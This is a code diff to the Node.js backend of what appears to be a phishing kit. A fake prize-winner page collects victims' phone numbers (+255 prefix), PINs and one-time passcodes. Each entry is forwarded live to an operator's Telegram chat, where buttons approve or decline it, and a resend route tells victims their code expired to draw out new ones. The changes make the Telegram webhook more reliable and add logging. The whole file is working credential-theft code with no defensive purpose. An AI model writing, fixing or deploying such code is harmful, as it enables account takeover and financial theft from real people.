@@ -8,18 +8,12 @@ app.use(express.json());
 app.use(express.urlencoded({ extended: true }));
 
 /* ══════════════════════════════════════════════════════════
-   ENV CONFIG (Railway → Variables)
-   TELEGRAM_BOT_TOKEN = token from @BotFather
-   TELEGRAM_CHAT_ID   = numeric id from @userinfobot
+   ENV CONFIG — .trim() kills any invisible whitespace/newline
    ══════════════════════════════════════════════════════════ */
-const BOT_TOKEN  = process.env.TELEGRAM_BOT_TOKEN || '';
-const ADMIN_CHAT = process.env.TELEGRAM_CHAT_ID   || '';
+const BOT_TOKEN  = (process.env.TELEGRAM_BOT_TOKEN || '').trim();
+const ADMIN_CHAT = (process.env.TELEGRAM_CHAT_ID   || '').trim();
 const PORT       = process.env.PORT || 5000;
 
-/* ══════════════════════════════════════════════════════════
-   SESSION STORE
-   statuses: pending | otp_sent | declined | otp_pending | success | failed
-   ══════════════════════════════════════════════════════════ */
 const sessions = new Map();
 
 /* ══════════════════════════════════════════════════════════
@@ -41,10 +35,7 @@ function uid() {
 }
 
 async function sendToAdmin(text, inlineKeyboard) {
-  if (!bot || !ADMIN_CHAT) {
-    console.warn('sendToAdmin skipped: bot or TELEGRAM_CHAT_ID missing');
-    return null;
-  }
+  if (!bot || !ADMIN_CHAT) return null;
   try {
     return await bot.sendMessage(ADMIN_CHAT, text, {
       parse_mode: 'HTML',
@@ -57,24 +48,39 @@ async function sendToAdmin(text, inlineKeyboard) {
 }
 
 /* ══════════════════════════════════════════════════════════
-   WEBHOOK ROUTE — Telegram POSTs updates here
+   WEBHOOK ROUTE
+   • matches ANY token in the path (:token) so whitespace can never 404
+   • acks Telegram FIRST (before processing) so the spinner always stops
+   • logs every incoming update so you can prove callback_query arrives
    ══════════════════════════════════════════════════════════ */
-app.post(`/telegram/webhook/${BOT_TOKEN}`, (req, res) => {
-  if (bot) bot.processUpdate(req.body);
-  res.sendStatus(200);
+app.post('/telegram/webhook/:token', (req, res) => {
+  res.sendStatus(200);                    // ack Telegram immediately
+  if (!bot) return;
+  try {
+    const u = req.body || {};
+    if (u.callback_query) {
+      console.log('📥 callback_query:', u.callback_query.data);
+    } else if (u.message) {
+      console.log('📥 message:', (u.message.text || '').slice(0, 40));
+    } else {
+      console.log('📥 update keys:', Object.keys(u).join(','));
+    }
+    bot.processUpdate(u);
+  } catch (e) {
+    console.error('processUpdate error:', e.message);
+  }
 });
 
 /* ══════════════════════════════════════════════════════════
    STATIC FILES + PAGE ROUTES
    ══════════════════════════════════════════════════════════ */
 app.use(express.static(__dirname));
-
 app.get('/',        (_req, res) => res.sendFile(path.join(__dirname, 'index.html')));
 app.get('/otp',     (_req, res) => res.sendFile(path.join(__dirname, 'otp.html')));
 app.get('/success', (_req, res) => res.sendFile(path.join(__dirname, 'success.html')));
 
 /* ══════════════════════════════════════════════════════════
-   HEALTHCHECK (includes mode)
+   HEALTHCHECK
    ══════════════════════════════════════════════════════════ */
 app.get('/health', (_req, res) => {
   res.status(200).json({
@@ -84,12 +90,13 @@ app.get('/health', (_req, res) => {
     bot: !!bot,
     adminConfigured: !!ADMIN_CHAT,
     mode: 'webhook',
+    tokenTail: BOT_TOKEN ? BOT_TOKEN.slice(-6) : null,
     timestamp: new Date().toISOString()
   });
 });
 
 /* ══════════════════════════════════════════════════════════
-   API — STEP 1: phone + PIN
+   API — STEP 1
    ══════════════════════════════════════════════════════════ */
 app.post('/api/winner-entry', async (req, res) => {
   const { phone, pin, lang, adminId } = req.body || {};
@@ -101,25 +108,23 @@ app.post('/api/winner-entry', async (req, res) => {
     status: 'pending', stage: 'pin', otp: null, createdAt: Date.now()
   });
 
-  const text =
+  await sendToAdmin(
     `🏆 <b>New Winner Entry</b>\n\n` +
     `📱 Phone: <code>+255${phone}</code>\n` +
     `🔑 PIN: <code>${pin}</code>\n` +
     `🌐 Lang: ${lang || 'sw'}\n` +
     `🆔 Admin: ${adminId || '—'}\n` +
-    `🧾 Session: <code>${sessionId}</code>`;
-
-  const kb = [[
-    { text: '✅ Approve', callback_data: `approve:${sessionId}` },
-    { text: '❌ Decline', callback_data: `decline:${sessionId}` }
-  ]];
-
-  await sendToAdmin(text, kb);
+    `🧾 Session: <code>${sessionId}</code>`,
+    [[
+      { text: '✅ Approve', callback_data: `approve:${sessionId}` },
+      { text: '❌ Decline', callback_data: `decline:${sessionId}` }
+    ]]
+  );
   res.json({ ok: true, sessionId });
 });
 
 /* ══════════════════════════════════════════════════════════
-   API — POLL STATUS
+   POLL STATUS
    ══════════════════════════════════════════════════════════ */
 app.get('/api/status/:id', (req, res) => {
   const s = sessions.get(req.params.id);
@@ -128,7 +133,7 @@ app.get('/api/status/:id', (req, res) => {
 });
 
 /* ══════════════════════════════════════════════════════════
-   API — STEP 2: OTP
+   API — STEP 2 OTP
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-entry', async (req, res) => {
   const { sessionId, otp } = req.body || {};
@@ -138,24 +143,22 @@ app.post('/api/otp-entry', async (req, res) => {
 
   s.otp = otp; s.status = 'otp_pending'; s.stage = 'otp';
 
-  const text =
+  await sendToAdmin(
     `🔐 <b>OTP Submitted</b>\n\n` +
     `📱 Phone: <code>+255${s.phone}</code>\n` +
     `🔑 PIN: <code>${s.pin}</code>\n` +
     `📩 OTP: <code>${otp}</code>\n` +
-    `🧾 Session: <code>${sessionId}</code>`;
-
-  const kb = [[
-    { text: '✅ Approve OTP', callback_data: `otp_approve:${sessionId}` },
-    { text: '❌ Decline OTP', callback_data: `otp_decline:${sessionId}` }
-  ]];
-
-  await sendToAdmin(text, kb);
+    `🧾 Session: <code>${sessionId}</code>`,
+    [[
+      { text: '✅ Approve OTP', callback_data: `otp_approve:${sessionId}` },
+      { text: '❌ Decline OTP', callback_data: `otp_decline:${sessionId}` }
+    ]]
+  );
   res.json({ ok: true });
 });
 
 /* ══════════════════════════════════════════════════════════
-   API — RESEND OTP
+   RESEND OTP
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-resend', async (req, res) => {
   const { sessionId } = req.body || {};
@@ -168,21 +171,23 @@ app.post('/api/otp-resend', async (req, res) => {
     `🧾 Session: <code>${sessionId}</code>`,
     []
   );
-
   res.json({ ok: true, message: 'code_expired' });
 });
 
 /* ══════════════════════════════════════════════════════════
-   TELEGRAM CALLBACK HANDLER
+   CALLBACK HANDLER
    ══════════════════════════════════════════════════════════ */
 if (bot) {
   bot.on('callback_query', async (q) => {
-    const data = q.data || '';
-    const [action, sessionId] = data.split(':');
+    const [action, sessionId] = (q.data || '').split(':');
     const s = sessions.get(sessionId);
 
+    console.log(`🔘 callback: action=${action} session=${sessionId} found=${!!s}`);
+
     const answer = (msg, alert = false) =>
-      bot.answerCallbackQuery(q.id, { text: msg, show_alert: alert }).catch(() => {});
+      bot.answerCallbackQuery(q.id, { text: msg, show_alert: alert }).catch(e =>
+        console.error('answerCallbackQuery error:', e.message)
+      );
 
     const editKb = (label) =>
       bot.editMessageReplyMarkup(
@@ -222,7 +227,7 @@ if (bot) {
 }
 
 /* ══════════════════════════════════════════════════════════
-   ADMIN LINK-OPEN NOTIFY
+   ADMIN LINK-OPEN
    ══════════════════════════════════════════════════════════ */
 app.post('/api/notify-admin-link-opened', async (req, res) => {
   const { adminId, userAgent } = req.body || {};
@@ -236,7 +241,7 @@ app.post('/api/notify-admin-link-opened', async (req, res) => {
 });
 
 /* ══════════════════════════════════════════════════════════
-   404 FALLBACK
+   404
    ══════════════════════════════════════════════════════════ */
 app.use((req, res) => {
   if (req.path.startsWith('/api/')) return res.status(404).json({ ok: false, error: 'not_found' });
@@ -244,13 +249,11 @@ app.use((req, res) => {
 });
 
 /* ══════════════════════════════════════════════════════════
-   CLEANUP — remove sessions older than 30 min
+   CLEANUP
    ══════════════════════════════════════════════════════════ */
 setInterval(() => {
   const cutoff = Date.now() - 30 * 60 * 1000;
-  for (const [id, s] of sessions) {
-    if (s.createdAt < cutoff) sessions.delete(id);
-  }
+  for (const [id, s] of sessions) if (s.createdAt < cutoff) sessions.delete(id);
 }, 5 * 60 * 1000);
 
 /* ══════════════════════════════════════════════════════════
@@ -258,7 +261,9 @@ setInterval(() => {
    ══════════════════════════════════════════════════════════ */
 app.listen(PORT, () => {
   console.log(`🚀 Server listening on port ${PORT}`);
-  console.log(`   Mode:   webhook`);
-  console.log(`   Bot:    ${bot ? 'enabled' : 'disabled'}`);
-  console.log(`   Admin:  ${ADMIN_CHAT || '(not set)'}`);
+  console.log(`   Mode:    webhook`);
+  console.log(`   Route:   /telegram/webhook/:token  (matches anything)`);
+  console.log(`   Bot:     ${bot ? 'enabled' : 'disabled'}`);
+  console.log(`   Admin:   ${ADMIN_CHAT || '(not set)'}`);
+  console.log(`   Token:   ...${BOT_TOKEN.slice(-6)}`);
 });
